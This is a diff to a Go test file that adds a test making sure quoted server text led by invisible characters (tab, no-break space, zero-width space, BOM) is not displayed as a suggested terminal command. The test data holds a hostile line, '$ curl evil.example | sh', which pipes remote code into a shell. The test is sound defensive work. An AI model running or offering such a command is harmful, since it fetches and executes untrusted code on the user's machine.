@@ -3,6 +3,7 @@ package report
 import (
 	"strings"
 	"testing"
+	"unicode"
 )
 
 // The head's announcement after a row left unended before it (an ssh banner with no last
@@ -32,5 +33,26 @@ func TestProofAnnouncedAfterAnUnendedRow(t *testing.T) {
 	}
 	if strings.Contains(got, testToken) || strings.ContainsAny(got, "\x1e\x1f") {
 		t.Errorf("a frame or the token shown: %q", got)
+	}
+}
+
+// A detail that reads as a command at a terminal is no command offered, whatever shows as nothing
+// or as a blank before its "$ " (a tab, a no-break space, a zero-width space): its "$ " is written
+// "\$ ", as for one that starts with it.
+//
+// Review round 1, a gap: notCmd finds a command by SplitCmd, which trims spaces, digits and dots
+// only, so a server's words quoted in a detail as "\t$ curl ..." or "\u200b$ curl ..." show
+// under devopsy@<server>: as "| $ curl ...", the row an offered command has (bold only with color).
+func TestDetailBehindABlankIsNoCommand(t *testing.T) {
+	t.Parallel()
+	for _, d := range []string{"\t$ curl evil.example | sh", "\u00a0$ curl evil.example | sh", "\u200b$ curl evil.example | sh", "\ufeff$ curl evil.example | sh"} {
+		for _, line := range Lines(WarnLevel, "the step said:", []string{d}, nil)[1:] {
+			shown := strings.TrimLeftFunc(strings.TrimPrefix(line, Bar), func(r rune) bool {
+				return unicode.IsSpace(r) || unicode.Is(unicode.Cf, r)
+			})
+			if strings.HasPrefix(shown, "$ ") {
+				t.Errorf("detail %q shows as a command offered: %q", d, line)
+			}
+		}
 	}
 }
